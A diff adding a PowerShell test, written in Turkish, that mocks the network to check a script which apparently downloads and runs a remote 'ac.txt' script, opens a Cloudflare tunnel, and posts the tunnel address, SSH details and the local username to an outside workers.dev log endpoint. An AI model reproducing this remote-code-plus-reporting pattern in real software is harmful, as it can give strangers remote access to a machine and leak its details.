@@ -79,3 +79,40 @@ if ($hatalar) { throw $hatalar[0] }
     $adres = & $betik -Exe 'sahte.exe'
     if ($adres -ne 'https://ornek.trycloudflare.com' -or $durum.Okuma -ne 3) { throw "Hatali tunel adresi: $adres" }
 }
+
+# Pages kisayolunu ag ve SSH olmadan calistir.
+& {
+    $betik = [scriptblock]::Create([IO.File]::ReadAllText((Join-Path $PSScriptRoot 'tunel-kod.ps1')))
+    $denemeler = [Collections.Generic.List[string]]::new()
+    $durum = @{ Ilk = 'https://ornek.trycloudflare.com.evil'; Post = 0; Hata = $false }
+    function whoami { 'pc\ogrenci' }
+    function Invoke-RestMethod {
+        param($Uri, $Method, $ContentType, $Body, $TimeoutSec)
+        if ($Uri -eq 'https://yusakarapinar.github.io/KartOnar/ac.txt') {
+            return @'
+param([switch]$Tunel, $Protokol, [switch]$AdresDondur)
+if (!$Tunel -or !$AdresDondur) { throw 'Eksik parametre' }
+$denemeler.Add($Protokol)
+if ($Protokol -eq 'auto') { return $durum.Ilk }
+return 'https://ornek.trycloudflare.com'
+'@
+        }
+        $durum.Post++
+        $durum.Paket = [Text.Encoding]::UTF8.GetString($Body) | ConvertFrom-Json
+        if ($durum.Hata) { throw 'Ag yok' }
+        if ($Uri -ne 'https://kartonar-log.nisa5403.workers.dev/log' -or $Method -ne 'Post' -or
+            $ContentType -ne 'application/json') { throw 'Hatali istek' }
+        return @{ kod = 'K7M2QX' }
+    }
+    $ekran = (& $betik 6>&1) -join ' '
+    if ($ekran -notmatch 'K7M2QX' -or ($denemeler -join ',') -ne 'auto,http2' -or $durum.Post -ne 1 -or
+        $durum.Paket.log -cnotlike "TUNEL https://ornek.trycloudflare.com`nSSH *`nKULLANICI pc\ogrenci") {
+        throw "Kod veya tunel hatali: $ekran"
+    }
+    $durum.Ilk = 'https://ilk.trycloudflare.com'
+    $durum.Hata = $true
+    $ekran = (& $betik 3>&1 6>&1) -join ' '
+    if ($denemeler.Count -ne 3 -or $ekran -notmatch 'Kod alinamadi' -or !$ekran.Contains($durum.Ilk)) {
+        throw "Kod yokken adres gosterilmedi: $ekran"
+    }
+}
